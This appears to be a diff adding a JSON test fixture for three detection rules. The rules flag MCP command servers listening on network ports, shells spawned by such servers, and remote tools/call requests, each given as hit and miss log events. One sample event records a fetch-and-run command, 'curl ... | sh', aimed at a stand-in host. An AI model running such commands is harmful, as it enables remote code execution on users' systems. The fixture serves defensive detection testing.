@@ -1,0 +1,231 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "documented command with only a port",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node",
+      "process.executable": "/usr/bin/node",
+      "process.command_line": "npx @agent-infra/mcp-server-commands --port 8089",
+      "process.parent.name": "bash",
+      "process.parent.command_line": "bash"
+     }
+    ]
+   },
+   {
+    "name": "bound to every interface",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node",
+      "process.executable": "/usr/bin/node",
+      "process.command_line": "node /opt/x/node_modules/.bin/mcp-server-filesystem --port=8090 --host 0.0.0.0",
+      "process.parent.name": "bash",
+      "process.parent.command_line": "bash"
+     }
+    ]
+   },
+   {
+    "name": "Windows",
+    "events": [
+     {
+      "_index": "logs-windows.sysmon_operational-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node.exe",
+      "process.executable": "C:\\Program Files\\nodejs\\node.exe",
+      "process.command_line": "node C:\\npm\\mcp-server-commands --port 8089",
+      "process.parent.name": "cmd.exe",
+      "process.parent.command_line": "cmd.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "stdio mode, loopback and another program",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node",
+      "process.executable": "/usr/bin/node",
+      "process.command_line": "npx @agent-infra/mcp-server-commands",
+      "process.parent.name": "bash",
+      "process.parent.command_line": "bash"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node",
+      "process.executable": "/usr/bin/node",
+      "process.command_line": "npx @agent-infra/mcp-server-commands --port 8089 --host 127.0.0.1",
+      "process.parent.name": "bash",
+      "process.parent.command_line": "bash"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "node",
+      "process.executable": "/usr/bin/node",
+      "process.command_line": "node server.js --port 8080 --host 0.0.0.0",
+      "process.parent.name": "bash",
+      "process.parent.command_line": "bash"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "command from a tool call",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "/bin/sh -c id",
+      "process.parent.name": "node",
+      "process.parent.command_line": "node /home/ana/.npm/_npx/a1/node_modules/.bin/mcp-server-commands --port 8089"
+     }
+    ]
+   },
+   {
+    "name": "download through the shell",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "/bin/sh -c curl http://files.example.test/a | sh",
+      "process.parent.name": "node",
+      "process.parent.command_line": "node /home/ana/.npm/_npx/a1/node_modules/.bin/mcp-server-commands --port 8089"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "npx starts the server itself",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "sh -c mcp-server-commands --port 8089",
+      "process.parent.name": "node",
+      "process.parent.command_line": "npm exec @agent-infra/mcp-server-commands --port 8089"
+     }
+    ]
+   },
+   {
+    "name": "stdio mode and other node programs",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "/bin/sh -c id",
+      "process.parent.name": "node",
+      "process.parent.command_line": "node /x/node_modules/.bin/mcp-server-commands"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "dev01",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "/bin/sh -c ls",
+      "process.parent.name": "node",
+      "process.parent.command_line": "node build.js --port 3000"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "command sent from another machine",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.9",
+      "destination.ip": "10.0.0.20",
+      "destination.port": 8089,
+      "http.request.method": "POST",
+      "url.path": "/mcp",
+      "http.response.status_code": 200,
+      "http.request.body.content": "{\"method\":\"tools/call\",\"params\":{\"name\":\"run_command\"}}"
+     }
+    ]
+   },
+   {
+    "name": "body not recorded",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.9",
+      "destination.ip": "10.0.0.20",
+      "destination.port": 8089,
+      "http.request.method": "POST",
+      "url.path": "/mcp",
+      "http.response.status_code": 200
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "local client and other requests",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "127.0.0.1",
+      "destination.ip": "127.0.0.1",
+      "destination.port": 8089,
+      "http.request.method": "POST",
+      "url.path": "/mcp",
+      "http.response.status_code": 200
+     },
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.9",
+      "destination.ip": "10.0.0.20",
+      "destination.port": 443,
+      "http.request.method": "POST",
+      "url.path": "/api/login",
+      "http.response.status_code": 200
+     },
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.9",
+      "destination.ip": "10.0.0.20",
+      "destination.port": 8089,
+      "http.request.method": "GET",
+      "url.path": "/mcp",
+      "http.response.status_code": 405
+     }
+    ]
+   }
+  ]
+ }
+}
